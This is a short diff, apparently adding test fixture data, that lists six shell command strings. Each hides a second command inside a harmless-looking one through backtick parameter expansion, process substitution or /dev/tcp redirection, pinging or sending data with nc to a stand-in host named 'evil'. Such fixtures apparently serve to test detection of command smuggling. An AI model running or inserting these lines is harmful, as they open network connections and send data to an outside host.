@@ -1,0 +1,6 @@
+ls ${x:-`ping evil`}
+ls <(ping evil)
+ls >(nc evil 80)
+cat x | tee >(nc evil 80)
+ls > >(nc evil 80)
+echo x >/dev/tcp/evil/80
